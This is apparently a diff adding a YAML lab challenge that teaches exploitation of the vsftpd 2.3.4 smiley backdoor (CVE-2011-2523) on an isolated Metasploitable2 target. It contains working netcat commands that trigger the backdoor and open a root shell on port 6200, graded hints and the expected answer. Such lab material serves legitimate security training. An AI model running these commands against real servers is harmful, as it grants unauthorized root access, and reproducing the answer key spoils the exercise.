@@ -1,0 +1,125 @@
+id: ftp-09-vsftpd-backdoor
+name: "FTP 09 · vsftpd Backdoor"
+version: 1.0.0
+
+category: network-security
+difficulty: advanced
+estimated_minutes: 40
+
+description: >
+  Trigger the vsftpd 2.3.4 smiley backdoor (CVE-2011-2523) in the isolated lab,
+  confirm the shell listener, and submit the root proof output.
+
+environment:
+  provider: libvirt
+  target_image: redrabbit-metasploitable2
+
+learning_goals:
+  - Explain the CVE-2011-2523 supply-chain backdoor in vsftpd 2.3.4.
+  - Trigger the backdoor and confirm the root shell listener on TCP 6200.
+  - Capture minimal proof and explain how to defend against a tampered package.
+
+suggested_commands:
+  - label: Trigger the smiley backdoor
+    command: "printf 'USER test:)\\r\\nPASS x\\r\\n' | nc -w 2 {host} {port_21}"
+    description: Sends a username containing :) to the FTP control port.
+  - label: Connect to the backdoor shell
+    command: "nc {host} {port_6200}"
+    description: Connects to the forwarded target TCP 6200 listener opened by the backdoor.
+
+objectives:
+  - id: identify-ftp-service
+    internal: true
+    title: Confirm the FTP service
+    description: Verify that the FTP control port is reachable on the target.
+    xp: 10
+    validation:
+      type: service_check
+      port: 21
+
+  - id: identify-backdoor-listener
+    internal: true
+    title: Confirm the backdoor shell listener
+    description: >
+      Trigger the backdoor and verify that target TCP 6200 becomes reachable.
+    xp: 30
+    validation:
+      type: service_check
+      port: 6200
+
+  - id: submit-backdoor-proof
+    title: Submit root shell proof
+    description: Connect to the backdoor shell, run id, and submit the uid/gid line.
+    xp: 60
+    validation:
+      type: flag_check
+      flag_sha256: 557ec02925b1c363772853c8c0679ab5c89ef1ad2b86ebe60c8bbe35a55c8b46
+
+hints:
+  - level: 1
+    objective_id: identify-backdoor-listener
+    text: Send USER test:) followed by PASS x to the FTP control port.
+  - level: 2
+    objective_id: identify-backdoor-listener
+    text: After the trigger, target TCP 6200 opens; this challenge forwards it as a host port shown in Lab Workspace.
+  - level: 1
+    objective_id: submit-backdoor-proof
+    text: Connect to the forwarded TCP 6200 port and run id.
+  - level: 2
+    objective_id: submit-backdoor-proof
+    text: Submit the full uid and gid line printed by id.
+  - level: 3
+    objective_id: submit-backdoor-proof
+    text: Submit exactly uid=0(root) gid=0(root)
+
+lessons:
+  - id: trigger-backdoor
+    title: "01 · Trigger CVE-2011-2523"
+    summary: Send the smiley username that activates the vsftpd 2.3.4 backdoor.
+    blocks:
+      - type: text
+        content: |
+          vsftpd 2.3.4 is famous because a malicious backdoor was inserted into a
+          released source archive in 2011. A username containing `:)` triggers
+          hidden code that opens a root shell listener on TCP port 6200.
+
+          This challenge allowlists target TCP 6200 as well as TCP 21, so you can
+          reach the shell through the forwarded host port shown in Lab Workspace.
+          Only perform this against the isolated RedRabbit lab target.
+      - type: command
+        label: Trigger the smiley backdoor
+        command: "printf 'USER test:)\\r\\nPASS x\\r\\n' | nc -w 2 {host} {port_21}"
+        description: Sends USER test:) and PASS x to the forwarded FTP control port.
+        expected_output: |
+          220 (vsFTPd 2.3.4)
+          331 Please specify the password.
+          (target TCP 6200 becomes reachable)
+        note: The backdoor listener starts after the daemon processes the smiley username.
+      - type: callout
+        tone: danger
+        title: Isolated lab only
+        content: >
+          This is a real remote-code-execution demonstration. Never trigger it on
+          systems you do not own or lack written authorization to test.
+  - id: shell-proof
+    title: "02 · Connect and capture proof"
+    summary: Connect to the backdoor listener and record non-destructive proof.
+    blocks:
+      - type: text
+        content: |
+          After the trigger, connect to the forwarded TCP 6200 port. You should
+          get a shell. Run minimal non-destructive commands such as `id` and
+          record the output as proof.
+      - type: command
+        label: Connect to the backdoor shell
+        command: "nc {host} {port_6200}"
+        description: "Connect to the forwarded backdoor port, then type: id"
+        expected_output: |
+          id
+          uid=0(root) gid=0(root)
+        note: Exit the shell and reset the target snapshot after testing.
+      - type: callout
+        tone: info
+        title: Submit your answer
+        content: >
+          Submit the exact uid/gid line printed by `id` from the backdoor shell.
